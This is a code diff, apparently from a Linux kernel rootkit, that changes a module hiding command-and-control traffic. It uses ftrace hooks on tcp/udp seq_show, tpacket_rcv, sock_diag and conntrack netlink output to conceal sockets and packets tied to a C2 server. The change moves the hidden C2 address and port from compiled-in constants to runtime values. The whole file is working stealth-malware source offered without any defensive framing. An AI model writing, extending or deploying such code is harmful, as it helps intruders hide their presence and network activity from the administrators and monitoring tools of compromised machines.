@@ -2,8 +2,7 @@
 #include "../include/hiding_tcp.h"
 #include "../include/audit.h"
 #include "../ftrace/ftrace_helper.h"
-
-#define PORT 8081
+#include "../include/dyn.h"
 
 static asmlinkage long (*orig_tcp4_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_tcp6_seq_show)(struct seq_file *seq, void *v);
@@ -12,25 +11,10 @@ static asmlinkage long (*orig_udp6_seq_show)(struct seq_file *seq, void *v);
 static int (*orig_tpacket_rcv)(struct sk_buff *skb, struct net_device *dev,
                                 struct packet_type *pt, struct net_device *orig_dev);
 
-static const struct in6_addr ipv6_ip_ = YOUR_SRV_IPv6;
-static __be32 cached_ipv4 = 0;
-
-static inline void init_cached_ip(void) {
-    if (unlikely(cached_ipv4 == 0))
-        cached_ipv4 = in_aton(YOUR_SRV_IP);
-}
-
+/* Hiding is by port only: the C2 IP and port are runtime values
+ * (dyn_port()), so nothing here depends on a compiled-in address. */
 static inline bool is_hidden_port(u16 port) {
-    return (port == PORT);
-}
-
-static inline bool is_hidden_ipv4(__be32 addr) {
-    init_cached_ip();
-    return (addr == cached_ipv4);
-}
-
-static inline bool is_hidden_ipv6(const struct in6_addr *addr) {
-    return ipv6_addr_equal(addr, &ipv6_ip_);
+    return (port == dyn_port());
 }
 
 static notrace bool should_hide_sock(struct sock *sk)
@@ -45,25 +29,10 @@ static notrace bool should_hide_sock(struct sock *sk)
     if (!inet)
         return false;
     
-    init_cached_ip();
-    
     sport = ntohs(inet->inet_sport);
     dport = ntohs(inet->inet_dport);
     
-    if (is_hidden_port(sport) || is_hidden_port(dport))
-        return true;
-    
-    if (sk->sk_family == AF_INET) {
-        if (is_hidden_ipv4(inet->inet_saddr) || is_hidden_ipv4(inet->inet_daddr))
-            return true;
-    }
-    
-    if (sk->sk_family == AF_INET6) {
-        if (is_hidden_ipv6(&sk->sk_v6_rcv_saddr) || is_hidden_ipv6(&sk->sk_v6_daddr))
-            return true;
-    }
-    
-    return false;
+    return is_hidden_port(sport) || is_hidden_port(dport);
 }
 
 static notrace asmlinkage long hooked_tcp4_seq_show(struct seq_file *seq, void *v)
@@ -158,9 +127,6 @@ static notrace int hooked_tpacket_rcv(struct sk_buff *skb, struct net_device *de
         
         iph = ip_hdr(skb);
         
-        if (is_hidden_ipv4(iph->daddr) || is_hidden_ipv4(iph->saddr))
-            return NET_RX_DROP;
-        
         hdr_len = iph->ihl * 4;
         
         if (iph->protocol == IPPROTO_TCP) {
@@ -191,9 +157,6 @@ static notrace int hooked_tpacket_rcv(struct sk_buff *skb, struct net_device *de
             goto out;
         
         ip6h = ipv6_hdr(skb);
-        
-        if (is_hidden_ipv6(&ip6h->daddr) || is_hidden_ipv6(&ip6h->saddr))
-            return NET_RX_DROP;
         
         if (ip6h->nexthdr == IPPROTO_TCP) {
             if (skb->len < sizeof(struct ipv6hdr) + sizeof(struct tcphdr))
@@ -230,23 +193,7 @@ static notrace bool should_hide_inet_diag(struct inet_diag_msg *diag)
     sport = ntohs(diag->id.idiag_sport);
     dport = ntohs(diag->id.idiag_dport);
     
-    if (is_hidden_port(sport) || is_hidden_port(dport))
-        return true;
-    
-    if (diag->idiag_family == AF_INET) {
-        if (is_hidden_ipv4(diag->id.idiag_src[0]) || 
-            is_hidden_ipv4(diag->id.idiag_dst[0]))
-            return true;
-    }
-    
-    else if (diag->idiag_family == AF_INET6) {
-        struct in6_addr *src = (struct in6_addr *)diag->id.idiag_src;
-        struct in6_addr *dst = (struct in6_addr *)diag->id.idiag_dst;
-        if (is_hidden_ipv6(src) || is_hidden_ipv6(dst))
-            return true;
-    }
-    
-    return false;
+    return is_hidden_port(sport) || is_hidden_port(dport);
 }
 
 notrace long filter_sock_diag_messages(unsigned char *buf, long len)
@@ -321,11 +268,12 @@ notrace long filter_conntrack_messages(unsigned char *buf, long len)
     long remaining = len;
     long new_len = 0;
     bool any_filtered = false;
-    unsigned char *ip_bytes = (unsigned char *)&cached_ipv4;
-    
-    init_cached_ip();
+    __be32 c2ip = READ_ONCE(dyn_srv_ip);
+    unsigned char *ip_bytes = (unsigned char *)&c2ip;
     
     if (len <= 0 || len > 131072)
+        return len;
+    if (c2ip == 0)
         return len;
     
     while (remaining >= sizeof(struct nlmsghdr)) {
@@ -406,8 +354,6 @@ static struct ftrace_hook hooks[] = {
 
 notrace int hiding_tcp_init(void)
 {
-    init_cached_ip();
-    
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 }
 
